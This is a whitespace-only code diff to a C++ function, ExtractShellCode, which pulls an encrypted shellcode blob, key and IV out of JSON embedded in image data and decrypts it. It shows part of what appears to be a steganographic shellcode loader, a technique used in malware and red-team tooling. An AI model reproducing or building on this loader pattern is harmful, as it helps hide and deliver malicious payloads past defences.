@@ -83,9 +83,9 @@ ImageInfo ExtractShellCode(const Vector<BYTE>& ImageBlob) {
     }
 
     MyString json_str((const char*)&json_bytes[0], json_bytes.size());
-    
+
     Json j = Json::parse(json_str);
-    
+
     MyString key_b64  = j.value("key", "");
     MyString iv_b64   = j.value("iv", "");
     MyString blob_b64 = j.value("blob", "");
@@ -95,6 +95,6 @@ ImageInfo ExtractShellCode(const Vector<BYTE>& ImageBlob) {
     }
 
     result.shellcode = decryptShellCode(key_b64, iv_b64, blob_b64);
-    
+
     return result;
 }
